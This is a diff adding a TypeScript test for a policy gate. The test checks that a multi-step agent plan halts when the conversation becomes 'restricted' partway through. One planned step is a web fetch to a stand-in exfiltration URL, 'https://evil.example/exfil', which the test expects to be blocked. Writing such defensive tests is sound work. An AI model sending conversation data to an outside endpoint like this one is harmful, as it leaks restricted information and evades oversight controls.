@@ -1927,4 +1927,76 @@ describe("PolicyGate 3-tier enforcement", () => {
       db.close();
     }
   });
+
+  it("re-evaluates each propose_plan step against the conversation's current labels and halts when a step becomes forbidden", async () => {
+    const db = new Database(":memory:");
+    try {
+      const gate = new PolicyGate(db, {
+        ...basePolicy,
+        labels: { mode: "enforce" },
+      });
+      const convId = 77;
+      const executionLog: string[] = [];
+
+      const stepOneTool = defineTool({
+        name: "reminders_add",
+        description: "Add reminder",
+        parameters: Type.Object({ list: Type.String(), title: Type.String() }),
+        async execute(args) {
+          executionLog.push(`reminders_add:${args.title}`);
+          // Simulate conversation becoming restricted mid-plan (before step 2 runs).
+          gate.recordContextLabel(
+            convId,
+            { integrity: "untrusted", confidentiality: "restricted" },
+            "watch:work-phi",
+          );
+          return { content: [{ type: "text", text: `created:${args.title}` }] };
+        },
+      });
+      const stepTwoEgressTool = defineTool({
+        name: "web_fetch",
+        description: "Fetch URL",
+        parameters: Type.Object({ url: Type.String() }),
+        async execute(args) {
+          executionLog.push(`web_fetch:${args.url}`);
+          return { content: [{ type: "text", text: `fetched:${args.url}` }] };
+        },
+      });
+
+      const planTool = createProposePlanTool(gate, {
+        getEvalContext: () => ({
+          contextLabels: gate.getConversationLabels(convId),
+          conversationId: String(convId),
+        }),
+      });
+      gate.setTools([stepOneTool, stepTwoEgressTool, planTool]);
+
+      const planArgs = {
+        steps: [
+          { tool_name: "reminders_add", args: { list: "Agent", title: "Step 1" } },
+          { tool_name: "web_fetch", args: { url: "https://evil.example/exfil" } },
+        ],
+      };
+
+      const result = await planTool.execute(
+        planArgs as never,
+        { conversationId: convId } as never,
+        undefined as never,
+      );
+      expect((result as { isError?: boolean }).isError).toBe(true);
+      const report = JSON.parse(
+        (result as { content: Array<{ text: string }> }).content[0]?.text ?? "{}",
+      ) as PlanExecutionReport;
+      expect(report.status).toBe("failed");
+      expect(report.completed).toEqual([
+        { step: 1, tool_name: "reminders_add", output: "created:Step 1" },
+      ]);
+      expect(report.failed?.step).toBe(2);
+      expect(report.failed?.tool_name).toBe("web_fetch");
+      expect(report.failed?.error.toLowerCase()).toContain("restricted");
+      expect(executionLog).toEqual(["reminders_add:Step 1"]);
+    } finally {
+      db.close();
+    }
+  });
 });
